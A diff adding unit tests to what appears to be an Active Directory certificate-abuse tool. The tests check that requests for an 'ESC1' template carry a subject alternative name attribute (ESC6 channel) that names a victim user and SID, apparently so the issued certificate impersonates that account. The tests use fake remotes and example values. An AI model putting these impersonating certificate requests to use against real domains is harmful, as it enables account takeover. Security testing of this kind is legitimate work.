@@ -247,3 +247,75 @@ def test_wcce_worker_never_echoes_the_exception_text(monkeypatch) -> None:
     assert result["errors"] == ["Certificate enrollment unavailable (RuntimeError)"]
     assert SECRET not in json.dumps(result)
     assert connection.disconnected
+
+
+# SAN request attribute (ESC6 channel) serialization ------------------------------------
+
+SID_URI = (
+    "tag:microsoft.com,2022-09-14:sid:S-1-5-21-1151514997-1173878538-915083476-1105"
+)
+
+
+def _attrs(**payload) -> str:
+    base = {"template": "ESC1", "upn": "", "sid_uri": "", "san_channel": "both"}
+    return icpr_worker.attributes({**base, **payload})
+
+
+def test_san_attribute_joins_the_upn_and_sid_url_with_an_ampersand() -> None:
+    result = _attrs(upn="victim@example.test", sid_uri=SID_URI, san_channel="attribute")
+
+    assert result == (
+        f"CertificateTemplate:ESC1\nsan:upn=victim@example.test&url={SID_URI}"
+    )
+
+
+def test_both_channel_still_emits_the_request_attribute() -> None:
+    assert _attrs(upn="victim@example.test", sid_uri=SID_URI) == (
+        f"CertificateTemplate:ESC1\nsan:upn=victim@example.test&url={SID_URI}"
+    )
+
+
+def test_csr_channel_emits_no_request_attribute() -> None:
+    # ESC1 carries the names in the CSR, so the request attribute stays empty.
+    assert _attrs(upn="victim@example.test", sid_uri=SID_URI, san_channel="csr") == (
+        "CertificateTemplate:ESC1"
+    )
+
+
+def test_a_sid_url_without_a_upn_is_still_serialized() -> None:
+    assert _attrs(sid_uri=SID_URI, san_channel="attribute") == (
+        f"CertificateTemplate:ESC1\nsan:url={SID_URI}"
+    )
+
+
+def test_a_bare_request_still_carries_only_the_template() -> None:
+    assert _attrs() == "CertificateTemplate:ESC1"
+
+
+def test_wcce_worker_serializes_the_sid_url_request_attribute(monkeypatch) -> None:
+    from impacket.dcerpc.v5.ndr import NULL
+
+    from ce2t.transport import wcce_worker
+
+    reply = wcce_worker.RequestResponse()
+    reply["ORPCthat"]["flags"] = 0
+    reply["ORPCthat"]["extensions"] = NULL
+    reply["pdwRequestId"], reply["pdwDisposition"], reply["ErrorCode"] = 9, 3, 0
+    for name, data in (
+        ("pctbCertChain", b""),
+        ("pctbEncodedCert", b"\x30\x01"),
+        ("pctbDispositionMessage", "Issued\x00".encode("utf-16le")),
+    ):
+        reply[name]["cb"], reply[name]["pb"] = len(data), data
+    remote = FakeRemote(wcce_worker.RequestResponse(reply.getData()))
+
+    result, _ = _wcce(
+        monkeypatch, remote, upn="victim@example.test", sid_uri=SID_URI,
+        san_channel="attribute",
+    )
+
+    request, _ = remote.sent[0]
+    assert request["pwszAttributes"] == (
+        f"CertificateTemplate:ESC1\nsan:upn=victim@example.test&url={SID_URI}\0"
+    )
+    assert result["disposition"] == "issued"
